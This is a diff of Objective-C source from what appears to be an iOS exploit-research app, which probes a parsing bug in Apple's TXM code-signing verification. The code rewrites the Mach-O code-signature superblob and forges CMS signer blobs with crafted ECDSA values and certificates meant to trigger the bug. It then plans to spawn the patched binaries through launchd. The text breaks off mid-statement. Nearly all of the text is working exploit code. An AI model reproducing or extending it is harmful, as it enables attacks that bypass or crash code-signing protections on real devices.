@@ -11,6 +11,8 @@
 #import <errno.h>
 #import <fcntl.h>
 #import <signal.h>
+#import <dlfcn.h>
+#import <sys/syscall.h>
 #import <spawn.h>
 #import <stdatomic.h>
 #import <string.h>
@@ -964,12 +966,187 @@ static BOOL KPXT4DigestKindForDigestOID(NSData *oidData, int *outHashKind, NSDat
     return NO;
 }
 
-static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BOOL isTrig) {
+static uint32_t KPXT6BE32(const uint8_t *p) {
+    return ((uint32_t)p[0] << 24) | ((uint32_t)p[1] << 16) | ((uint32_t)p[2] << 8) | (uint32_t)p[3];
+}
+
+static void KPXT6WriteBE32(uint8_t *p, uint32_t v) {
+    p[0] = (uint8_t)(v >> 24);
+    p[1] = (uint8_t)(v >> 16);
+    p[2] = (uint8_t)(v >> 8);
+    p[3] = (uint8_t)v;
+}
+
+static uint32_t KPXT6LE32(const uint8_t *p) {
+    uint32_t v = 0;
+    memcpy(&v, p, 4);
+    return v;
+}
+
+static uint64_t KPXT6BE64(const uint8_t *p) {
+    return ((uint64_t)KPXT6BE32(p) << 32) | (uint64_t)KPXT6BE32(p + 4);
+}
+
+static BOOL KPXT6LocateMachoCS(NSData *macho, uint32_t *outDataOffAbs, uint32_t *outDataSize, uint32_t *outLCCmdFileOff) {
+    if (!macho || macho.length < 32) return NO;
+    const uint8_t *b = (const uint8_t *)macho.bytes;
+    size_t total = macho.length;
+    uint64_t sliceOff = 0;
+
+    if (b[0] == 0xfe && b[1] == 0xed && b[2] == 0xfa && b[3] == 0xcf) {
+        sliceOff = 0;
+    } else if (b[0] == 0xca && b[1] == 0xfe && b[2] == 0xba && (b[3] == 0xbe || b[3] == 0xbf)) {
+        BOOL is64 = (b[3] == 0xbf);
+        uint32_t nfat = KPXT6BE32(b + 8);
+        size_t stride = is64 ? 32 : 20;
+        if (nfat == 0 || nfat > 64) return NO;
+        if (8 + (uint64_t)nfat * stride > total) return NO;
+        BOOL found = NO;
+        for (uint32_t i = 0; i < nfat; i++) {
+            const uint8_t *ap = b + 8 + (size_t)i * stride;
+            uint32_t cput = KPXT6BE32(ap);
+            if (cput == 0x0100000c) {
+                uint64_t off = is64 ? KPXT6BE64(ap + 8) : (uint64_t)KPXT6BE32(ap + 8);
+                uint64_t sz = is64 ? KPXT6BE64(ap + 16) : (uint64_t)KPXT6BE32(ap + 12);
+                if (off + sz > total || sz < 32) return NO;
+                sliceOff = off;
+                found = YES;
+                break;
+            }
+        }
+        if (!found) return NO;
+    } else {
+        return NO;
+    }
+
+    if (sliceOff + 32 > total) return NO;
+    const uint8_t *mb = b + sliceOff;
+    if (KPXT6LE32(mb) != 0xfeedfacf) return NO;
+    uint32_t ncmds = KPXT6LE32(mb + 16);
+    if (ncmds == 0 || ncmds > 4096) return NO;
+    uint64_t cmdOff = sliceOff + 32;
+    for (uint32_t i = 0; i < ncmds; i++) {
+        if (cmdOff + 8 > total) return NO;
+        uint32_t cmd = KPXT6LE32(b + cmdOff);
+        uint32_t cmdsize = KPXT6LE32(b + cmdOff + 4);
+        if (cmdsize < 8 || cmdOff + cmdsize > total) return NO;
+        if (cmd == 0x1d) {
+            if (cmdsize < 16) return NO;
+            uint32_t dataoff = KPXT6LE32(b + cmdOff + 8);
+            uint32_t datasize = KPXT6LE32(b + cmdOff + 12);
+            uint64_t absOff = sliceOff + (uint64_t)dataoff;
+            if (datasize < 16 || absOff + datasize > total) return NO;
+            if (outDataOffAbs) *outDataOffAbs = (uint32_t)absOff;
+            if (outDataSize) *outDataSize = datasize;
+            if (outLCCmdFileOff) *outLCCmdFileOff = (uint32_t)cmdOff;
+            return YES;
+        }
+        cmdOff += cmdsize;
+    }
+    return NO;
+}
+
+static BOOL KPXT6ParseSuperblob(NSData *sb, NSArray<NSNumber *> **outTypes, NSArray<NSData *> **outBlobs) {
+    if (!sb || sb.length < 12) return NO;
+    const uint8_t *b = (const uint8_t *)sb.bytes;
+    size_t n = sb.length;
+    if (KPXT6BE32(b) != 0xfade0cc0) return NO;
+    uint32_t count = KPXT6BE32(b + 8);
+    if (count == 0 || count > 512) return NO;
+    if (12 + (uint64_t)count * 8 > n) return NO;
+
+    NSMutableArray<NSNumber *> *types = [NSMutableArray arrayWithCapacity:count];
+    NSMutableArray<NSData *> *blobs = [NSMutableArray arrayWithCapacity:count];
+    for (uint32_t i = 0; i < count; i++) {
+        const uint8_t *ep = b + 12 + (size_t)i * 8;
+        uint32_t type = KPXT6BE32(ep);
+        uint32_t off = KPXT6BE32(ep + 4);
+        if ((uint64_t)off + 8 > n) return NO;
+        uint32_t blen = KPXT6BE32(b + off + 4);
+        if (blen < 8 || (uint64_t)off + blen > n) return NO;
+        [types addObject:@(type)];
+        [blobs addObject:[NSData dataWithBytes:b + off length:blen]];
+    }
+    if (outTypes) *outTypes = types;
+    if (outBlobs) *outBlobs = blobs;
+    return YES;
+}
+
+static NSData *KPXT6MakeBlobWrapper(NSData *cmsPayload) {
+    if (!cmsPayload || cmsPayload.length == 0) return nil;
+    uint64_t total = 8 + (uint64_t)cmsPayload.length;
+    if (total > UINT32_MAX) return nil;
+    NSMutableData *d = [NSMutableData dataWithLength:total];
+    uint8_t *p = (uint8_t *)d.mutableBytes;
+    KPXT6WriteBE32(p, 0xfade0b01);
+    KPXT6WriteBE32(p + 4, (uint32_t)total);
+    memcpy(p + 8, cmsPayload.bytes, cmsPayload.length);
+    return d;
+}
+
+static NSData *KPXT6RebuildSuperblobReplacingSlot(NSData *origSB, uint32_t slotType, NSData *newBlob) {
+    NSArray<NSNumber *> *types = nil;
+    NSArray<NSData *> *blobs = nil;
+    if (!KPXT6ParseSuperblob(origSB, &types, &blobs) || !newBlob.length) return nil;
+    if (types.count != blobs.count || types.count == 0) return nil;
+
+    NSMutableArray<NSNumber *> *outTypes = [NSMutableArray array];
+    NSMutableArray<NSData *> *outBlobs = [NSMutableArray array];
+    BOOL replaced = NO;
+    for (NSUInteger i = 0; i < types.count; i++) {
+        uint32_t t = [types[i] unsignedIntValue];
+        [outTypes addObject:types[i]];
+        if (t == slotType && !replaced) {
+            [outBlobs addObject:newBlob];
+            replaced = YES;
+        } else {
+            [outBlobs addObject:blobs[i]];
+        }
+    }
+    if (!replaced) {
+        [outTypes addObject:@(slotType)];
+        [outBlobs addObject:newBlob];
+    }
+
+    NSUInteger count = outBlobs.count;
+    uint64_t cur = 12 + (uint64_t)count * 8;
+    cur = (cur + 7) & ~7ULL;
+    uint64_t *offs = (uint64_t *)calloc(count, sizeof(uint64_t));
+    if (!offs) return nil;
+    for (NSUInteger i = 0; i < count; i++) {
+        offs[i] = cur;
+        NSData *bl = outBlobs[i];
+        cur += bl.length;
+        cur = (cur + 7) & ~7ULL;
+        if (cur > 64ULL * 1024 * 1024) {
+            free(offs);
+            return nil;
+        }
+    }
+    uint64_t totalLen = cur;
+    NSMutableData *out = [NSMutableData dataWithLength:(NSUInteger)totalLen];
+    uint8_t *p = (uint8_t *)out.mutableBytes;
+    KPXT6WriteBE32(p, 0xfade0cc0);
+    KPXT6WriteBE32(p + 4, (uint32_t)totalLen);
+    KPXT6WriteBE32(p + 8, (uint32_t)count);
+    for (NSUInteger i = 0; i < count; i++) {
+        KPXT6WriteBE32(p + 12 + i * 8, [outTypes[i] unsignedIntValue]);
+        KPXT6WriteBE32(p + 12 + i * 8 + 4, (uint32_t)offs[i]);
+        NSData *bl = outBlobs[i];
+        if (bl.length) memcpy(p + offs[i], bl.bytes, bl.length);
+    }
+    free(offs);
+    return out;
+}
+
+static NSData *KPXT6BuildECSignerCMS(NSData *origCMS, NSData *signerCertDER, NSArray<NSData *> *middleCerts,
+                                    BOOL appendOrigCerts, int zMode, NSData *contentForZ1, BOOL isTrig) {
     NSDictionary *scd = KPXT4ExtractCertDict(signerCertDER);
     if (!scd) return nil;
-    NSData *eContent = nil;
     NSMutableArray<NSData *> *origG = nil;
-    if (!KPXTExtractGenuineCertsAndUUID(origCMS, &origG, nil, &eContent) || !eContent.length) return nil;
+    NSData *eContent = nil;
+    if (!KPXTExtractGenuineCertsAndUUID(origCMS, &origG, nil, &eContent)) return nil;
+    if (!origG) origG = [NSMutableArray array];
 
     const uint8_t *b = (const uint8_t *)origCMS.bytes;
     size_t total = origCMS.length;
@@ -978,7 +1155,6 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     NSMutableArray<NSValue *> *sdCh = [NSMutableArray array];
     if (!KPCollectChildSpans(b, total, sd.contentOff, sd.contentLen, sdCh)) return nil;
 
-    // Find signerInfos SET (0x31): distinguish from digestAlgorithms SET by SignerInfo SEQ starting with INTEGER version (0x02)
     NSInteger siIdx = -1;
     for (NSUInteger i = 0; i < sdCh.count; i++) {
         KPDerSpan sp;
@@ -1004,8 +1180,11 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     if (!KPDerReadSpan(b, total, [sisCh[0] rangeValue].location, &siSp) || siSp.tag != 0x30) return nil;
     NSMutableArray<NSValue *> *siCh = [NSMutableArray array];
     if (!KPCollectChildSpans(b, total, siSp.contentOff, siSp.contentLen, siCh) || siCh.count < 5) return nil;
-    KPDerSpan digSp;
+
+    KPDerSpan verSp, digSp;
+    if (!KPDerReadSpan(b, total, [siCh[0] rangeValue].location, &verSp) || verSp.tag != 0x02) return nil;
     if (!KPDerReadSpan(b, total, [siCh[2] rangeValue].location, &digSp) || digSp.tag != 0x30) return nil;
+    NSData *verTLV = [NSData dataWithBytes:b + verSp.tlvOff length:verSp.tlvLen];
     NSMutableArray<NSValue *> *digCh = [NSMutableArray array];
     if (!KPCollectChildSpans(b, total, digSp.contentOff, digSp.contentLen, digCh) || digCh.count == 0) return nil;
     KPDerSpan digOidSp;
@@ -1024,18 +1203,25 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     KPDerSpan sp3;
     if (!KPDerReadSpan(b, total, r3.location, &sp3)) return nil;
     NSData *signedAttrsTLV = nil;
-    NSData *toHash = eContent;
+    NSData *signedAttrsSet = nil;
     if (sp3.tag == 0xa0) {
         signedAttrsTLV = [NSData dataWithBytes:b + sp3.tlvOff length:sp3.tlvLen];
-        toHash = KPDerMakeTLV(0x31, b + sp3.contentOff, sp3.contentLen);
+        signedAttrsSet = KPDerMakeTLV(0x31, b + sp3.contentOff, sp3.contentLen);
     }
 
     NSData *intR = nil;
     if (isTrig) {
+        NSData *toHash = nil;
+        if (zMode == 0) {
+            toHash = signedAttrsSet ?: (eContent.length ? eContent : contentForZ1);
+        } else {
+            toHash = contentForZ1.length ? contentForZ1 : (eContent.length ? eContent : signedAttrsSet);
+        }
+        if (!toHash) return nil;
         uint8_t digest[64];
         size_t dlen = 0;
         if (!KPXT4ComputeDigestForHashKind(hashKind, toHash, digest, &dlen)) return nil;
-        size_t takeLen = MIN(dlen, (size_t)32); // FIPS 186: leftmost min(hashBits, orderBits)
+        size_t takeLen = MIN(dlen, (size_t)32);
         uint8_t zmod[32];
         KPXT4DigestModQ(digest, takeLen, kXT4Q256, sizeof(kXT4Q256), zmod);
         intR = KPXT4DerMakeBigInt(zmod, 32);
@@ -1044,9 +1230,9 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
         intR = KPXT4DerMakeBigInt(&oneB, 1);
     }
     if (!intR) return nil;
-    NSMutableData *rs = [NSMutableData dataWithData:intR];
-    [rs appendData:intR];
-    NSData *sigSeq = KPDerMakeTLV(0x30, (const uint8_t *)rs.bytes, rs.length);
+    NSMutableData *rsBody = [NSMutableData dataWithData:intR];
+    [rsBody appendData:intR];
+    NSData *sigSeq = KPDerMakeTLV(0x30, (const uint8_t *)rsBody.bytes, rsBody.length);
     NSData *sigOctet = KPDerMakeTLV(0x04, (const uint8_t *)sigSeq.bytes, sigSeq.length);
 
     NSData *issTLV = scd[@"issuer"];
@@ -1055,20 +1241,20 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     [sidBody appendData:serTLV];
     NSData *newSID = KPDerMakeTLV(0x30, (const uint8_t *)sidBody.bytes, sidBody.length);
 
-    static const uint8_t kVer1Bytes[] = { 0x02, 0x01, 0x01 };
     NSMutableData *siBody = [NSMutableData data];
-    [siBody appendBytes:kVer1Bytes length:sizeof(kVer1Bytes)];
+    [siBody appendData:verTLV];
     [siBody appendData:newSID];
-    [siBody appendData:origDigAlgTLV]; // original digestAlgorithm unchanged -> signedAttrs messageDigest still matches eContent
+    [siBody appendData:origDigAlgTLV];
     if (signedAttrsTLV) [siBody appendData:signedAttrsTLV];
-    [siBody appendData:sigAlgTLV];    // matching ecdsa-with-SHA<same digest>
+    [siBody appendData:sigAlgTLV];
     [siBody appendData:sigOctet];
     NSData *newSI = KPDerMakeTLV(0x30, (const uint8_t *)siBody.bytes, siBody.length);
     NSData *newSignerInfos = KPDerMakeTLV(0x31, (const uint8_t *)newSI.bytes, newSI.length);
 
     NSMutableArray<NSData *> *certList = [NSMutableArray array];
     [certList addObject:signerCertDER];
-    [certList addObjectsFromArray:origG];
+    if (middleCerts.count) [certList addObjectsFromArray:middleCerts];
+    if (appendOrigCerts) [certList addObjectsFromArray:origG];
     NSMutableData *certsBody = [NSMutableData data];
     for (NSData *c in certList) [certsBody appendData:c];
     NSData *certsA0 = KPDerMakeTLV(0xa0, (const uint8_t *)certsBody.bytes, certsBody.length);
@@ -1083,12 +1269,16 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
             [sdBody appendData:certsA0];
             replacedCerts = YES;
         } else if ((NSInteger)i == siIdx) {
+            if (!replacedCerts) {
+                [sdBody appendData:certsA0];
+                replacedCerts = YES;
+            }
             [sdBody appendData:newSignerInfos];
         } else {
             [sdBody appendBytes:b + r.location length:r.length];
         }
     }
-    if (!replacedCerts) return nil;
+    if (!replacedCerts) [sdBody appendData:certsA0];
     NSData *newSD = KPDerMakeTLV(0x30, (const uint8_t *)sdBody.bytes, sdBody.length);
     NSData *newA0 = KPDerMakeTLV(0xa0, (const uint8_t *)newSD.bytes, newSD.length);
 
@@ -1111,6 +1301,37 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     return KPDerMakeTLV(0x30, (const uint8_t *)ciBody.bytes, ciBody.length);
 }
 
+static NSData *KPXT6PatchMachoCSRegion(NSData *origMacho, NSData *newSB, uint32_t dataOffAbs, uint32_t dataSize, BOOL *okOut) {
+    if (okOut) *okOut = NO;
+    if (!origMacho || !newSB || newSB.length > dataSize) return nil;
+    if ((uint64_t)dataOffAbs + dataSize > origMacho.length) return nil;
+    NSMutableData *m = [origMacho mutableCopy];
+    if (newSB.length) memcpy((uint8_t *)m.mutableBytes + dataOffAbs, newSB.bytes, newSB.length);
+    size_t padLen = dataSize - newSB.length;
+    if (padLen) memset((uint8_t *)m.mutableBytes + dataOffAbs + newSB.length, 0, padLen);
+    if (okOut) *okOut = YES;
+    return m;
+}
+
+static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInteger expectedCertCount, NSData **outEContent) {
+    (void)wantSignerCert;
+    NSMutableArray<NSData *> *g = nil;
+    NSData *ec = nil;
+    if (!cms.length || !KPXTExtractGenuineCertsAndUUID(cms, &g, nil, &ec)) {
+        return @"parse-back failed";
+    }
+    if (g.count != expectedCertCount) {
+        return [NSString stringWithFormat:@"cert count %lu != %lu", (unsigned long)g.count, (unsigned long)expectedCertCount];
+    }
+    NSInteger sidTag = 0;
+    NSInteger idx = KPXT4FindSignerIndex(cms, g, &sidTag, nil);
+    if (idx != 0 || sidTag != 0x30) {
+        return [NSString stringWithFormat:@"signerIdx=%ld sidTag=0x%lx (want idx=0 tag=0x30)", (long)idx, (long)sidTag];
+    }
+    if (outEContent) *outEContent = ec;
+    return nil;
+}
+
 #pragma mark v4 sequential TXM executor module
 
 @interface KPTXMWindowBugModule ()
@@ -1130,21 +1351,23 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
     self = [super init];
     if (self) {
         _identifier = @"root.txm.window_l4_oob";
-        _title = @"TXM X509 Chain L<4 Check v4";
-        _subtitle = @"24A446 TXM window L=1 via VerifyCertificateChain on X509 chain clone (unchanged TBS/SignerInfo) spawned by launchd from executable path after ret=0 preflight.";
+        _title = @"TXM ECDSA Window L<4 v6";
+        _subtitle = @"24A446 TXM bit-reader L=1 via cs_blob CMS (slot 0x10000, sel 24) and profile CMS on fresh-inode Mach-O copies via fcntl + launchd spawn.";
         _icon = @"exclamationmark.shield.fill";
         _section = KPTestSectionRoot;
         _excludedFromRunAll = YES;
         _lastRunPassed = NO;
-        _statusSummary = @"Not run (v4 preflight + X509 chain pairs)";
+        _statusSummary = @"Not run (v6 fresh-inode + fcntl)";
     }
     return self;
 }
 
 - (NSString *)runReport {
     self.lastRunPassed = NO;
-    self.statusSummary = @"Running v4";
-    NSMutableString *report = [NSMutableString stringWithString:@"=== KexProofV6 · TXM Bit-Reader L<4 Chain+SI Probe (v4.1) txm4-v1 ===\n"];
+    self.statusSummary = @"Running v6";
+    NSMutableString *report = [NSMutableString stringWithString:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6 (%s) ===\n"];
+    // Put ASCII marker via %s into report format? Keep explicit ASCII C string in binary:
+    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6 marker=%s ===\n", "txm6-v1"]];
 
     NSString *docsDir = KPXT4DocumentsDir();
     NSString *stagePath = [docsDir stringByAppendingPathComponent:@"txm_bug_stage.txt"];
@@ -1164,531 +1387,609 @@ static NSData *KPXT4BuildSIVariantCMS(NSData *origCMS, NSData *signerCertDER, BO
         struct timeval prevBt = {0};
         memcpy(&prevBt, prevBtData.bytes, sizeof(prevBt));
         bootChanged = (prevBt.tv_sec != btNow.tv_sec) || (prevBt.tv_usec != btNow.tv_usec);
-        [report appendFormat:@"Boottime check: prev=%lld.%06d now=%lld.%06d changed=%d\n",
-         (long long)prevBt.tv_sec, (int)prevBt.tv_usec, (long long)btNow.tv_sec, (int)btNow.tv_usec, bootChanged];
-    } else {
-        [report appendFormat:@"Boottime check: no previous boottime stored.\n"];
     }
     KPXT4WriteSmallSync(bootPath, [NSData dataWithBytes:&btNow length:sizeof(btNow)]);
     KPXT4FsyncDir(docsDir);
 
+    KPXT4Out(report, @"Device build=%@ machine=%@ pid=%d bootChanged=%d prevStage=%@",
+             KPXT4SysctlStr("kern.osversion"), KPXT4SysctlStr("hw.machine"), getpid(), bootChanged,
+             prevStageStr.length ? prevStageStr : @"(none)");
     if (prevStageStr.length) {
-        [report appendFormat:@"Previous stage file:\n%@\n", prevStageStr];
+        KPXT4Out(report, @"PREV_STAGE: %@", prevStageStr);
     }
     NSString *prevTrace = [NSString stringWithContentsOfFile:tracePath encoding:NSUTF8StringEncoding error:nil];
     if (prevTrace.length) {
         NSArray<NSString *> *lines = [prevTrace componentsSeparatedByString:@"\n"];
-        NSUInteger start = lines.count > 70 ? lines.count - 70 : 0;
+        NSUInteger start = lines.count > 80 ? lines.count - 80 : 0;
         NSMutableArray<NSString *> *tail = [NSMutableArray array];
         for (NSUInteger i = start; i < lines.count; i++) {
             if (lines[i].length) [tail addObject:lines[i]];
         }
-        [report appendFormat:@"=== PREVIOUS RUN TRACE TAIL (%lu lines) ===\n%@\n",
-         (unsigned long)tail.count, [tail componentsJoinedByString:@"\n"]];
+        KPXT4Out(report, @"=== PREVIOUS TRACE TAIL ===\n%@", [tail componentsJoinedByString:@"\n"]);
         NSString *prevSave = [docsDir stringByAppendingPathComponent:@"txm_bug_trace_prev.log"];
         [[NSFileManager defaultManager] removeItemAtPath:prevSave error:nil];
         [[NSFileManager defaultManager] moveItemAtPath:tracePath toPath:prevSave error:nil];
     }
     KPXT4FsyncDir(docsDir);
 
-    NSString *machine = KPXT4SysctlStr("hw.machine");
-    NSString *build = KPXT4SysctlStr("kern.osversion");
-    KPXT4Out(report, @"Device: %@ / %@ | pid=%d uid=%d euid=%d krwReady=%d bootChanged=%d prevStage=%@",
-             machine, build, getpid(), getuid(), geteuid(), krw_is_ready(), bootChanged,
-             prevStageStr.length ? prevStageStr : @"(none)");
-
-    if (!krw_is_ready()) {
-                KPXT4Out(report, @"VERDICT: KRW_NOT_READY (tap KRW (Terminus) first)");
-        self.statusSummary = @"KRW not ready";
-        return report;
-    }
-
     NSString *bundlePath = NSBundle.mainBundle.bundlePath;
     NSString *provPath = [bundlePath stringByAppendingPathComponent:@"embedded.mobileprovision"];
     NSData *origCMS = [NSData dataWithContentsOfFile:provPath];
-    if (!origCMS.length) {
-        NSString *alt = [NSBundle.mainBundle pathForResource:@"embedded" ofType:@"mobileprovision"];
-        if (alt) origCMS = [NSData dataWithContentsOfFile:alt];
-    }
-    NSMutableArray<NSData *> *genuineCerts = nil;
-    NSString *uuidStr = nil;
-    NSData *eContent = nil;
-    BOOL parsedCMS = origCMS.length ? KPXTExtractGenuineCertsAndUUID(origCMS, &genuineCerts, &uuidStr, &eContent) : NO;
-    KPXT4Out(report, @"Orig profile: len=%lu parsedCMS=%d genuineCerts=%lu uuid=%@ eContentLen=%lu",
-             (unsigned long)origCMS.length, parsedCMS, (unsigned long)genuineCerts.count,
-             uuidStr ?: @"(nil)", (unsigned long)eContent.length);
-    if (!parsedCMS || genuineCerts.count == 0) {
-        KPXT4Out(report, @"VERDICT: CMS_PARSE_FAIL");
-        KPXT4SetDurableStage(@"failed_cms_parse_v4");
-        return report;
-    }
-
     NSString *srcExecPath = NSBundle.mainBundle.executablePath;
     NSString *srcInfoPath = [bundlePath stringByAppendingPathComponent:@"Info.plist"];
     NSData *infoData = [NSData dataWithContentsOfFile:srcInfoPath];
-    NSString *execName = srcExecPath.lastPathComponent;
-    NSUInteger srcExecSize = [[[NSFileManager defaultManager] attributesOfItemAtPath:srcExecPath error:nil][NSFileSize] unsignedLongValue];
-    KPXT4Out(report, @"Bundle source: exec=%@ size=%lu infoPlist=%lu", execName, (unsigned long)srcExecSize, (unsigned long)infoData.length);
-    if (!srcExecPath.length || !srcExecSize || !infoData.length || !execName.length) {
-        KPXT4Out(report, @"VERDICT: BUNDLE_SRC_INVALID");
+    NSData *srcMacho = [NSData dataWithContentsOfFile:srcExecPath];
+    NSString *execName = srcExecPath.lastPathComponent ?: @"KexProofV6";
+
+    NSMutableArray<NSData *> *profG = nil;
+    NSData *profEContent = nil;
+    BOOL profOK = origCMS.length ? KPXTExtractGenuineCertsAndUUID(origCMS, &profG, nil, &profEContent) : NO;
+    KPXT4Out(report, @"Sources: machoLen=%lu provLen=%lu profParseOK=%d profCerts=%lu profEContentLen=%lu infoLen=%lu",
+             (unsigned long)srcMacho.length, (unsigned long)origCMS.length, profOK,
+             (unsigned long)profG.count, (unsigned long)profEContent.length, (unsigned long)infoData.length);
+    if (!profOK || !srcMacho.length || !infoData.length) {
+        KPXT4Out(report, @"VERDICT: V6_SRC_INVALID");
+        self.statusSummary = @"src invalid";
         return report;
     }
 
-    // Extract cert metadata & log (NSDictionary storage — fully ARC-managed)
-    NSMutableArray<NSDictionary *> *certDicts = [NSMutableArray array];
-    for (NSUInteger i = 0; i < genuineCerts.count; i++) {
-        NSDictionary *cd = KPXT4ExtractCertDict(genuineCerts[i]);
-        if (!cd) cd = @{ @"hk": @(0), @"ck": @(0), @"tbs": [NSData data], @"sigAlg": [NSData data],
-                         @"issuer": [NSData data], @"serial": [NSData data], @"subject": [NSData data],
-                         @"sigAlgOID": [NSData data], @"curveOID": [NSData data] };
-        [certDicts addObject:cd];
-        unsigned char h[32];
-        CC_SHA256(genuineCerts[i].bytes, (CC_LONG)genuineCerts[i].length, h);
-        NSData *saOid = cd[@"sigAlgOID"];
-        NSData *cvOid = cd[@"curveOID"];
-        KPXT4Out(report, @"  cert[%lu] len=%lu sha8=%@ sigAlgOID=%@ curveOID=%@ hk=%d ck=%d iss==subj=%d",
-                 (unsigned long)i, (unsigned long)genuineCerts[i].length, KPXT4HexShort(h, 8),
-                 KPXT4DataShortHex(saOid, 16), KPXT4DataShortHex(cvOid, 12),
-                 [cd[@"hk"] intValue], [cd[@"ck"] intValue], [cd[@"issuer"] isEqualToData:cd[@"subject"]]);
-    }
-
-    NSInteger sidTag = 0;
-    NSString *siInfo = nil;
-    NSInteger signerIdx = KPXT4FindSignerIndex(origCMS, genuineCerts, &sidTag, &siInfo);
-    KPXT4Out(report, @"CMS SignerInfo: signerIdx=%ld sidTag=0x%lx %@ (all genuine certs count=%lu, byte-identical CMS SignerInfo/eContent preserved in all variants)",
-             (long)signerIdx, (long)sidTag, siInfo ?: @"", (unsigned long)genuineCerts.count);
-
-    // Build chain-edge pairs (i signed by j: issuer[i] == subject[j]) preferring non-signer i first.
-    NSMutableArray<NSArray<NSNumber *> *> *pairs = [NSMutableArray array];
-    for (int pass = 0; pass < 2; pass++) {
-        for (NSUInteger i = 0; i < genuineCerts.count; i++) {
-            if ((pass == 0) == (i == (NSUInteger)signerIdx)) continue;
-            NSDictionary *cdI = certDicts[i];
-            if ([cdI[@"hk"] intValue] == 0) continue;
-            for (NSUInteger j = 0; j < genuineCerts.count; j++) {
-                if (i == j) continue;
-                NSDictionary *cdJ = certDicts[j];
-                if ([cdJ[@"ck"] intValue] == 0) continue;
-                if (![cdI[@"issuer"] isEqualToData:cdJ[@"subject"]]) continue;
-                [pairs addObject:@[@(i), @(j)]];
+    uint32_t csDataOff = 0, csDataSize = 0, csLcOff = 0;
+    BOOL locOK = KPXT6LocateMachoCS(srcMacho, &csDataOff, &csDataSize, &csLcOff);
+    NSData *origSB = locOK ? [srcMacho subdataWithRange:NSMakeRange(csDataOff, csDataSize)] : nil;
+    NSArray<NSNumber *> *sbTypes = nil;
+    NSArray<NSData *> *sbBlobs = nil;
+    BOOL sbOK = origSB ? KPXT6ParseSuperblob(origSB, &sbTypes, &sbBlobs) : NO;
+    NSData *origCSBlobCMS = nil;
+    NSData *origCDBlob = nil;
+    NSMutableString *sbSummary = [NSMutableString string];
+    if (sbOK) {
+        for (NSUInteger i = 0; i < sbTypes.count; i++) {
+            uint32_t t = [sbTypes[i] unsignedIntValue];
+            NSData *bl = sbBlobs[i];
+            const uint8_t *bp = (const uint8_t *)bl.bytes;
+            uint32_t m = bl.length >= 4 ? KPXT6BE32(bp) : 0;
+            [sbSummary appendFormat:@"t=0x%x:m=0x%x:l=%lu ", t, m, (unsigned long)bl.length];
+            if (t == 0x10000 && bl.length > 8 && m == 0xfade0b01) {
+                origCSBlobCMS = [bl subdataWithRange:NSMakeRange(8, bl.length - 8)];
             }
+            if (t == 0) origCDBlob = bl;
         }
     }
-    KPXT4Out(report, @"Found %lu X509 chain signature edges to mutate (non-signer edges first)", (unsigned long)pairs.count);
+    KPXT4Out(report, @"cs_blob: locOK=%d dataOff=%u dataSize=%u sbParseOK=%d origCSCMSLen=%lu CDLen=%lu slots=[%@]",
+             locOK, csDataOff, csDataSize, sbOK, (unsigned long)origCSBlobCMS.length,
+             (unsigned long)origCDBlob.length, sbSummary);
 
-    NSMutableArray<NSDictionary *> *runPlan = [NSMutableArray array];
-    [runPlan addObject:@{ @"label": @"baseline-orig-profile", @"kind": @"BASELINE", @"trigger": @(NO), @"cms": origCMS }];
-    for (NSUInteger pi = 0; pi < pairs.count; pi++) {
-        NSUInteger i = [pairs[pi][0] unsignedIntegerValue];
-        NSUInteger j = [pairs[pi][1] unsignedIntegerValue];
-        NSDictionary *ci = certDicts[i];
-        NSDictionary *cj = certDicts[j];
-        int cjCk = [cj[@"ck"] intValue];
-        const char *qTag = cjCk == 1 ? "q256" : (cjCk == 2 ? "q384" : "q521");
-        for (int p = 0; p < 2; p++) {
-            BOOL isTrig = (p == 1);
-            NSData *clone = KPXT4CloneCertWithWindowSig(ci, cjCk, isTrig);
-            if (!clone) {
-                KPXT4Out(report, @"clone build FAILED for pair i=%lu j=%lu", (unsigned long)i, (unsigned long)j);
+    if (!sbOK || !origCSBlobCMS.length) {
+        KPXT4Out(report, @"VERDICT: V6_CSBLOB_CMS_NOT_FOUND (cannot locate type=0x10000 CSMAGIC_BLOBWRAPPER)");
+        self.statusSummary = @"cs_blob CMS not found";
+        KPXT4SetDurableStage(@"v6_failed_no_csblob_cms");
+        return report;
+    }
+
+    NSData *cSafe = KPXTBlob(kXT_CERT_S_SAFE, sizeof(kXT_CERT_S_SAFE));
+    NSData *cTrig = KPXTBlob(kXT_CERT_S_TRIG, sizeof(kXT_CERT_S_TRIG));
+
+    // Build cs_blob CMS variants: compact (signer cert only -> fits original datasize) and full (with orig certs for fcntl)
+    NSArray<NSString *> *csLabels = @[@"cs-sa", @"cs-cd"];
+    NSMutableArray<NSDictionary *> *csVariants = [NSMutableArray array];
+    for (NSUInteger vi = 0; vi < csLabels.count; vi++) {
+        int zMode = (vi == 0) ? 0 : 1;
+        NSString *baseLabel = csLabels[vi];
+        for (int t = 0; t < 2; t++) {
+            BOOL isTrig = (t == 1);
+            NSData *sc = isTrig ? cTrig : cSafe;
+            NSData *compact = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, NO, zMode, origCDBlob, isTrig);
+            NSData *full = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, YES, zMode, origCDBlob, isTrig);
+            NSString *lbl = [NSString stringWithFormat:@"%@-%@", baseLabel, isTrig ? @"TRIG" : @"SAFE"];
+            if (!compact || !full) {
+                KPXT4Out(report, @"[%@] CMS build FAILED (compact=%d full=%d)", lbl, compact != nil, full != nil);
                 continue;
             }
-            NSDictionary *clonedCi = KPXT4ExtractCertDict(clone);
-            BOOL cloneOK = (clonedCi != nil) &&
